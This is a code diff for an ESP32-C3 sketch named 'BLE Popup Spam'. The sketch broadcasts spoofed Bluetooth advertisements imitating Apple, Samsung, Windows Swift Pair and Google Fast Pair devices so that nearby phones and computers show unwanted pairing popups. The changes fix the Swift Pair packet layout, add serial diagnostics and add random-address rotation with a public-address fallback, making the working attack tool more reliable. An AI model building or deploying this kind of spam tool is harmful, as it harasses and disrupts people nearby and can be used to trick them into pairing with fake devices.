@@ -1,32 +1,32 @@
 /*
- * BLE Popup Spam — Apple / Samsung / Windows Swift Pair / Fast Pair
+ * BLE Popup Spam - Apple / Samsung / Windows Swift Pair / Fast Pair
  * ESP32-C3 SuperMini
+ *
+ * Serial @115200 reports every rejected call and a 5 s ok/fail counter.
  */
 
 #include <NimBLEDevice.h>
+#include <esp_bt.h>
 #include <esp_random.h>
 #include <string.h>
 
-/* ble_hs_id_set_rnd lives in ble_hs.h, which isn't on the sketch include
-   path on this core/lib combo. Declare it; the symbol is linked regardless. */
-extern "C" int ble_hs_id_set_rnd(const uint8_t *rand_addr);
-
-/* numeric equivalents so we don't depend on any NimBLE macro being visible */
-#define ADV_FOREVER      0x7FFFFFFF
-#define OWN_ADDR_RANDOM  0x01
-#define CONN_MODE_NON    0x00
-#define DISC_MODE_GEN    0x02
-#define ITVL_FAST_MIN    0x0020   // 20 ms
-#define ITVL_FAST_MAX    0x0030   // 30 ms
+/* Declared here rather than relying on host/ble_hs.h being on the include
+   path. Both symbols are exported by the linked NimBLE host. */
+extern "C" {
+int ble_hs_id_set_rnd(const uint8_t *rand_addr);
+int ble_hs_synced(void);
+}
 
 /* ================= CONFIG ================= */
-#define CYCLE_MS        45
+#define CYCLE_MS        45     /* ms between packets                     */
+#define HOLD_CYCLES     1      /* repeat each packet N cycles (1 = off)  */
 #define LED_PIN         8
+#define DIAG            1      /* 0 to silence serial logging            */
+#define RANDOMIZE_ADDR  1      /* 0 to always use the public address     */
 #define ENABLE_APPLE    1
 #define ENABLE_SAMSUNG  1
 #define ENABLE_WINDOWS  1
 #define ENABLE_FASTPAIR 1
-#define RANDOMIZE_NAME  1
 /* ========================================== */
 
 static const esp_power_level_t TXP = ESP_PWR_LVL_P9;
@@ -73,90 +73,146 @@ static const uint8_t NAME_COUNT = sizeof(NAMES) / sizeof(NAMES[0]);
 
 static ble_gap_adv_params advParams;
 static uint8_t pktBuf[31];
+static uint8_t lastBuf[31];
+static uint8_t lastLen = 0;
+static uint8_t holdLeft = 0;
+static uint32_t g_ok = 0, g_fail = 0;
 
-static void emit(const uint8_t *data, uint8_t len) {
+/* ---------- radio ---------- */
+
+static bool advStart(uint8_t ownAddrType) {
+  return ble_gap_adv_start(ownAddrType, NULL, BLE_HS_FOREVER,
+                           &advParams, NULL, NULL) == 0;
+}
+
+static bool emit(const uint8_t *data, uint8_t len) {
   ble_gap_adv_stop();
 
+#if RANDOMIZE_ADDR
   uint8_t b[6];
   esp_fill_random(b, 6);
-  b[5] |= 0xC0;                     // random static address
-  ble_hs_id_set_rnd(b);
+  b[5] |= 0xC0;                        /* random static: top bits 11 */
+  int rc = ble_hs_id_set_rnd(b);
+  if (rc && DIAG) Serial.printf("id_set_rnd rc=%d\n", rc);
+#endif
 
-  if (ble_gap_adv_set_data(data, len) != 0) return;
+  if (ble_gap_adv_set_data(data, len) != 0) {
+    if (DIAG) Serial.printf("set_data failed len=%u\n", len);
+    g_fail++;
+    return false;
+  }
 
-  ble_gap_adv_start(OWN_ADDR_RANDOM, NULL, ADV_FOREVER,
-                    &advParams, NULL, NULL);
+#if RANDOMIZE_ADDR
+  if (advStart(BLE_OWN_ADDR_RANDOM)) { g_ok++; return true; }
+  if (DIAG) Serial.println("random addr rejected, falling back to public");
+#endif
+
+  if (advStart(BLE_OWN_ADDR_PUBLIC)) { g_ok++; return true; }
+
+  if (DIAG) Serial.println("adv_start failed on both address types");
+  g_fail++;
+  return false;
 }
+
+/* Sends a new packet and arms the hold counter. */
+static void transmit(const uint8_t *data, uint8_t len) {
+  memcpy(lastBuf, data, len);
+  lastLen = len;
+  holdLeft = HOLD_CYCLES > 1 ? (HOLD_CYCLES - 1) : 0;
+  emit(lastBuf, lastLen);
+}
+
+/* ---------- packet builders ---------- */
 
 static void buildSwiftPair(const char *name) {
   uint8_t n = strlen(name);
-  if (n > 22) n = 22;
-  pktBuf[0] = 1 + 2 + 5 + n;
+  if (n > 24) n = 24;                  /* 31 - 7 header bytes */
+  pktBuf[0] = 6 + n;                   /* type + company + 3 payload + name */
   pktBuf[1] = 0xFF;
-  pktBuf[2] = 0x06; pktBuf[3] = 0x00;
-  pktBuf[4] = 0x03;
-  pktBuf[5] = 0x00;
-  pktBuf[6] = 0x80;
-  pktBuf[7] = 0x00;
-  pktBuf[8] = 0x00;
-  memcpy(pktBuf + 9, name, n);
-  emit(pktBuf, 9 + n);
+  pktBuf[2] = 0x06; pktBuf[3] = 0x00;  /* Microsoft */
+  pktBuf[4] = 0x03;                    /* Swift Pair beacon ID */
+  pktBuf[5] = 0x00;                    /* sub-scenario: pairing over LE only */
+  pktBuf[6] = 0x80;                    /* reserved RSSI byte */
+  memcpy(pktBuf + 7, name, n);
+  transmit(pktBuf, 7 + n);
 }
+
+/* ---------- lifecycle ---------- */
 
 void setup() {
   Serial.begin(115200);
+  delay(400);
   pinMode(LED_PIN, OUTPUT);
   digitalWrite(LED_PIN, HIGH);
 
   NimBLEDevice::init("");
   NimBLEDevice::setPower(TXP);
-  delay(300);                       // let the host finish syncing
+
+  uint32_t t0 = millis();
+  while (!ble_hs_synced()) {
+    if (millis() - t0 > 5000) {
+      if (DIAG) Serial.println("host never synced, continuing anyway");
+      break;
+    }
+    delay(10);
+  }
 
   memset(&advParams, 0, sizeof(advParams));
-  advParams.conn_mode   = CONN_MODE_NON;
-  advParams.disc_mode   = DISC_MODE_GEN;
-  advParams.itvl_min    = ITVL_FAST_MIN;
-  advParams.itvl_max    = ITVL_FAST_MAX;
-  advParams.channel_map = 7;
+  advParams.conn_mode   = BLE_GAP_CONN_MODE_NON;
+  advParams.disc_mode   = BLE_GAP_DISC_MODE_GEN;
+  advParams.itvl_min    = 0x0020;      /* 20 ms */
+  advParams.itvl_max    = 0x0030;      /* 30 ms */
+  advParams.channel_map = 7;           /* all three channels */
+  advParams.high_duty_cycle = 0;
 
-  Serial.println("BLE spam running");
+  if (DIAG) {
+    Serial.printf("ready, base addr %s\n",
+                  NimBLEDevice::getAddress().toString().c_str());
+  }
 }
 
 void loop() {
-  uint32_t r = esp_random() % 100;
-  bool fired = false;
+  static uint32_t lastBeat = 0;
+
+  if (holdLeft > 0) {
+    holdLeft--;
+    emit(lastBuf, lastLen);
+  } else {
+    uint32_t r = esp_random() % 100;
+    bool fired = false;
 
 #if ENABLE_APPLE
-  if (r < 42) {
-    uint8_t i = esp_random() % (sizeof(APPLE) / 31);
-    emit(APPLE[i], 31);
-    fired = true;
-  }
+    if (r < 42) {
+      transmit(APPLE[esp_random() % (sizeof(APPLE) / 31)], 31);
+      fired = true;
+    }
 #endif
 #if ENABLE_SAMSUNG
-  if (!fired && r >= 42 && r < 64) {
-    uint8_t i = esp_random() % (sizeof(SAMSUNG) / 31);
-    emit(SAMSUNG[i], 31);
-    fired = true;
-  }
+    if (!fired && r >= 42 && r < 64) {
+      transmit(SAMSUNG[esp_random() % (sizeof(SAMSUNG) / 31)], 31);
+      fired = true;
+    }
 #endif
 #if ENABLE_WINDOWS
-  if (!fired && r >= 64 && r < 90) {
-#if RANDOMIZE_NAME
-    buildSwiftPair(NAMES[esp_random() % NAME_COUNT]);
-#else
-    buildSwiftPair("AirPods Pro");
-#endif
-    fired = true;
-  }
+    if (!fired && r >= 64 && r < 90) {
+      buildSwiftPair(NAMES[esp_random() % NAME_COUNT]);
+      fired = true;
+    }
 #endif
 #if ENABLE_FASTPAIR
-  if (!fired) {
-    uint8_t i = esp_random() % (sizeof(FASTPAIR) / 7);
-    emit(FASTPAIR[i], 7);
-  }
+    if (!fired) {
+      transmit(FASTPAIR[esp_random() % (sizeof(FASTPAIR) / 7)], 7);
+    }
 #endif
+  }
 
-  digitalWrite(LED_PIN, !digitalRead(LED_PIN));
+  if (millis() - lastBeat > 5000) {
+    lastBeat = millis();
+    if (DIAG) Serial.printf("ok=%lu fail=%lu\n", g_ok, g_fail);
+    digitalWrite(LED_PIN, HIGH);
+  } else {
+    digitalWrite(LED_PIN, !digitalRead(LED_PIN));
+  }
+
   delay(CYCLE_MS);
 }
